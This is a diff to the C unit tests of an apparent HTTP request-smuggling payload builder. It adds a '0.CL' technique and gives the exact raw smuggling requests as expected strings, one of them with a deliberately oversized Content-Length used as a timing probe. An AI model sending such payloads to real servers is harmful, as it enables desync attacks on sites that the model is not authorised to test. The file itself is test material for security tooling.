@@ -27,6 +27,8 @@ static void test_parse_technique(void)
     assert(rh_smuggle_parse_technique("cl.cl", &t) == RH_OK && t == RH_SMUGGLE_CL_CL);
     assert(rh_smuggle_parse_technique("te.te", &t) == RH_OK && t == RH_SMUGGLE_TE_TE);
     assert(rh_smuggle_parse_technique("TE.TE", &t) == RH_OK && t == RH_SMUGGLE_TE_TE);
+    assert(rh_smuggle_parse_technique("0.cl", &t) == RH_OK && t == RH_SMUGGLE_0_CL);
+    assert(rh_smuggle_parse_technique("0.CL", &t) == RH_OK && t == RH_SMUGGLE_0_CL);
     assert(rh_smuggle_parse_technique("CL.TE", &t) == RH_OK && t == RH_SMUGGLE_CL_TE);
     assert(rh_smuggle_parse_technique("bogus", &t) == RH_ERR_PARSE);
     printf("test_parse_technique passed\n");
@@ -169,6 +171,36 @@ static void test_cl_cl(void)
     printf("test_cl_cl passed\n");
 }
 
+/* --- 0.CL: plain POST, one Content-Length, smuggled as the body --- */
+static void test_0_cl(void)
+{
+    rh_buf out;
+    rh_err e = rh_smuggle_build(RH_SMUGGLE_0_CL, "vulnerable-website.com", "/", "SMUGGLED", -1, -1,
+                                 RH_TE_OBFS_DUPE, &out);
+    assert(e == RH_OK);
+    const char *expected = "POST / HTTP/1.1\r\n"
+                           "Host: vulnerable-website.com\r\n"
+                           "Content-Length: 8\r\n"
+                           "\r\n"
+                           "SMUGGLED";
+    check("0.CL (default, CL matches body)", &out, expected);
+    rh_buf_free(&out);
+
+    /* cl1 override LARGER than the body: the timing-based 0.CL tell -
+     * back-end hangs waiting for bytes the front-end never sends */
+    e = rh_smuggle_build(RH_SMUGGLE_0_CL, "x", "/", "AB", 100, -1, RH_TE_OBFS_DUPE, &out);
+    assert(e == RH_OK);
+    const char *expected_hang = "POST / HTTP/1.1\r\n"
+                                "Host: x\r\n"
+                                "Content-Length: 100\r\n"
+                                "\r\n"
+                                "AB";
+    check("0.CL (cl1=100, body short on purpose)", &out, expected_hang);
+    rh_buf_free(&out);
+
+    printf("test_0_cl passed\n");
+}
+
 /* --- overrides let the caller build an intentionally "wrong" payload,
  * e.g. for off-by-one boundary testing - the builder must never
  * "correct" what's asked for --- */
@@ -210,6 +242,7 @@ signed main(void)
     test_cl_te_matches_portswigger_example();
     test_te_cl_matches_portswigger_example();
     test_cl_cl();
+    test_0_cl();
     test_overrides_never_corrected();
     test_rejects_empty_smuggled();
     printf("all T3.2 smuggling payload builder checks passed\n");
